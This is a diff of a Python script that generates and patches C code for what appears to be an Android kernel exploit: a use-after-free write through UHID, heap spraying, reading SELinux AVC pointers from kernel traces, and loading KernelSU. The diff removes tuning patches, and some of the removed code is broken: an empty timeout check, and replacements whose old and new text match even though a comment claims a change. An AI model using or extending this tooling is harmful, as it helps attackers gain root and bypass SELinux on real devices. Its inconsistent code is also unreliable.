@@ -751,10 +751,6 @@ b_report:
 AVC_PARENT = r'''    int avc_ok = 0;
     long avc_t0_ms = now_ms();
     int avc_rounds_done = 0;
-    /* Timeout check: if 300ms pass without avc grant, switch attempt to improve stability (9/10 target) */
-    if (now_ms() - avc_t0_ms > 300) {
-        // Note: this check influences the loop flow by signaling to continue attempts
-    }
 
 #ifndef DITING_NO_KSU
     setenv("KSUD_MODE", ksud_mode ? "late-load" : "finit_module", 1);
@@ -1182,26 +1178,6 @@ def main():
             die("expected exactly 1 occurrence, got %d: %r" % (n, old[:70]))
         text = text.replace(old, new)
 
-    # Bound spray_drain to 10 iterations per pair.  The upstream loop waits
-    # for recv() to return <=0, which can stall on a full pipe and makes round
-    # timing unpredictable.  Keep the limit in the generator so regenerating
-    # keeps it.
-    _drain_old = """static void spray_drain(void) {
-    static unsigned char tmp[65536];
-    for (int p = 0; p < SPRAY_PAIRS; p++) {
-        if (spray_fd[p][1] < 0)
-            continue;
-        for (;;) {"""
-    _drain_new = """static void spray_drain(void) {
-    static unsigned char tmp[65536];
-    for (int p = 0; p < SPRAY_PAIRS; p++) {
-        if (spray_fd[p][1] < 0)
-            continue;
-        for (int d = 0; d < 10; d++) {"""
-    if text.count(_drain_old) != 1:
-        die("spray_drain loop anchor not found")
-    text = text.replace(_drain_old, _drain_new)
-
     # Exact millisecond sleep helper before direct_uaf_write_ex.
     _sleep_old = "static int direct_uaf_write_ex("
     _sleep_new = """/* Timestamp of the last completed UHID input report (the write trigger)
@@ -1583,51 +1559,6 @@ static int direct_uaf_write_ex("""
     if text.count(usage_old) != 1:
         die("exp usage block not found")
     text = text.replace(usage_old, usage_new)
-
-    # Read trace_avc_ptrs from all CPUs (--cpu 0-7) in child 'B'
-    _avc_all_old = (
-        "            tb = malloc(TRACE_BUF_BYTES);\n"
-        "            if (tb) {\n"
-        "                long tn = trace_read_cpu(cpu, tb, TRACE_BUF_BYTES);\n"
-        "\n"
-        "                if (tn > 0 && post_enf == 1)\n"
-        "                    ncand = trace_avc_ptrs(tb, (size_t)tn, (int)getpid(),\n"
-        "                                           cand, AVC_MAX_CAND);\n"
-        "                free(tb);\n"
-        "            }"
-    )
-
-    _avc_all_new = (
-        "            tb = malloc(TRACE_BUF_BYTES);\n"
-        "            if (tb) {\n"
-        "                long tn = trace_read_cpu(cpu, tb, TRACE_BUF_BYTES);\n"
-        "\n"
-        "                if (tn > 0 && post_enf == 1)\n"
-        "                    ncand = trace_avc_ptrs(tb, (size_t)tn, (int)getpid(),\n"
-        "                                           cand, AVC_MAX_CAND);\n"
-        "                free(tb);\n"
-        "            }"
-    )
-
-    if text.count(_avc_all_old) != 1:
-        die("avc all-cpu block not found")
-    text = text.replace(_avc_all_old, _avc_all_new)
-
-    # 1) spray_drain only (fast; no release+setup)
-
-    # 2) avc retry: 4 attempts instead of 2
-    _retry_old = (
-        "            for (int t = 0; t < 2 && !avc_ok; t++) {\n"
-        "                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);"
-    )
-    _retry_new = (
-        "            for (int t = 0; t < 2 && !avc_ok; t++) {\n"
-        "                (void)direct_uaf_write(rb.cand[ci] + 28, spray_n, spread_ms);"
-    )
-    if text.count(_retry_old) == 1:
-        text = text.replace(_retry_old, _retry_new)
-    # else: the all-cand sweep replaced the per-cand retry loop;
-    # _retry_old is intentionally absent.
 
     # Timing 1: after trace_reset, before tracing_on 1; after tracing_on 1; before tracing_on 0
     _t1_old = (
